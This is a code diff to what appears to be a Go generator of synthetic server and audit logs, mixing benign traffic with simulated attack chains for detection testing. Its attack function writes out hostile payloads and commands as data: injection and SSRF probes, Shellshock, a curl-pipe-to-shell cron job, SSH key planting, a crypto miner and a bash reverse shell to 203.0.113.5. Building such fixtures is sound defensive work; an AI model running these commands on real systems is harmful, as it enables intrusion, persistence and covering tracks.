@@ -95,7 +95,7 @@ func Benign(r *rand.Rand, at time.Time) Line {
 	inside := fmt.Sprintf("10.20.%d.%d", r.IntN(4), 1+r.IntN(250))
 	switch n := r.IntN(100); {
 	case n < 72:
-		uri := pick(r, []string{"/", "/products", "/products?page=2&sort=price", "/api/cart", "/login", "/static/app.js", "/search?q=select+a+union+member", "/blog/why-or-how", "/images/logo.png"})
+		uri := pick(r, []string{"/", "/products", "/products?page=2&sort=price", "/api/cart", "/login", "/static/app.js", "/search?q=select+a+union+member", "/blog/why-or-how", "/c++/guide?ref=a|b;c", "/search?q=script+for+cats", "/images/logo.png"})
 		status := 200
 		if r.IntN(60) == 0 {
 			uri, status = "/favicon-old.ico", 404
@@ -108,7 +108,7 @@ func Benign(r *rand.Rand, at time.Time) Line {
 	case n < 86:
 		return syslog(at, host, "sudo", fmt.Sprintf(" %s : TTY=pts/0 ; PWD=/home/%s ; USER=root ; COMMAND=%s", user, user, pick(r, []string{"/usr/bin/systemctl restart nginx", "/usr/bin/apt update", "/usr/bin/tail /var/log/syslog", "/usr/bin/find /srv -name core"})))
 	case n < 88:
-		return execve(at, host, user, pick(r, [][]string{{"/usr/bin/ls", "-la", "/tmp/"}, {"modprobe", "overlay"}, {"/sbin/auditctl", "-l"}, {"/usr/bin/python3", "/srv/report.py"}})...)[1] // rate limits can lose the other record
+		return execve(at, host, user, pick(r, [][]string{{"/usr/bin/ls", "-la", "/tmp/"}, {"modprobe", "overlay"}, {"/sbin/auditctl", "-l"}, {"/usr/bin/python3", "/srv/report.py"}, {"chmod", "0755", "/srv/run.sh"}, {"docker", "run", "-v", "/srv/data:/data", "nginx"}, {"curl", "-s", "https://example.com/health"}})...)[1] // rate limits can lose the other record
 	case n < 89:
 		return consoleLogin(at, "IAMUser", user, inside, "Success", "Yes")
 	case n < 90:
@@ -148,6 +148,14 @@ func Attack(r *rand.Rand, end time.Time) []Line {
 		web(step(3*time.Second), scan, "GET", "/", 200, "${${lower:j}ndi:ldap://203.0.113.5/a}"),
 		web(step(5*time.Second), scan, "POST", "/uploads/avatar.php", 200, browser),
 	)
+	for _, uri := range []string{"/search?q=%3Cscript%3Ealert(1)%3C/script%3E", "/ping?host=127.0.0.1;id", "/preview?url=http://169.254.169.254/latest/meta-data/iam/",
+		"/?page=php://filter/convert.base64-encode/resource=index", "/?class.module.classLoader.resources.context.parent.pipeline.first.suffix=.jsp"} {
+		add(web(at, scan, "GET", uri, 404, browser))
+	}
+	add(web(at, scan, "GET", "/cgi-bin/status", 404, "() { :;}; /bin/bash -c id"), web(at, scan, "GET", "/.env", 200, browser))
+	for i := range 20 { // db-1 accepts only keys
+		add(syslog(at, "db-1", fmt.Sprintf("sshd[%d]", 700+i), fmt.Sprintf("Connection closed by authenticating user root %s port %d [preauth]", brute, 41000+i)))
+	}
 	for i := range 25 { // looking for open ports
 		add(firewall(at, brute, "192.0.2.10", 20+i*13))
 	}
@@ -172,6 +180,16 @@ func Attack(r *rand.Rand, end time.Time) []Line {
 		syslog(step(10*time.Second), "web-1", "sudo", "  backup : TTY=pts/3 ; PWD=/ ; USER=root ; COMMAND=/bin/bash -c bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
 		syslog(step(10*time.Second), "web-1", "sudo", "  backup : TTY=pts/3 ; PWD=/ ; USER=root ; COMMAND=/bin/rm -f /var/log/auth.log"),
 	)
+	for range 5 {
+		add(syslog(at, "web-1", "su[4200]", "pam_unix(su:auth): authentication failure; logname=backup uid=34 euid=0 tty=/dev/pts/3 ruser=backup rhost=  user=root"))
+	}
+	add(syslog(at, "web-1", "usermod[4210]", "add 'sysd' to group 'sudo'"),
+		syslog(at, "web-1", "CRON[4220]", "(root) CMD (curl -s http://203.0.113.5/u | sh)"))
+	for _, args := range [][]string{{"sh", "-c", "curl -s http://203.0.113.5/u | sh"}, {"sh", "-c", "echo ssh-ed25519 AAAAC3Nz >> /root/.ssh/authorized_keys"},
+		{"chmod", "u+s", "/var/tmp/.s"}, {"sh", "-c", "unset HISTFILE; id"}, {"docker", "run", "-v", "/:/host", "--privileged", "alpine"},
+		{"/usr/lib/.x/xmrig", "-o", "stratum+tcp://203.0.113.5:3333"}, {"bash", "-c", "bash -i >& /dev/tcp/203.0.113.5/443 0>&1"}} {
+		add(execve(at, "web-1", "backup", args...)...)
+	}
 	add(execve(step(5*time.Second), "web-1", "backup", "/tmp/.x/linpeas", "-a")...)
 	add(execve(step(5*time.Second), "web-1", "backup", "/sbin/insmod", "/root/.x/rk.ko")...)
 	add(execve(step(5*time.Second), "web-1", "backup", "auditctl", "-e", "0")...)
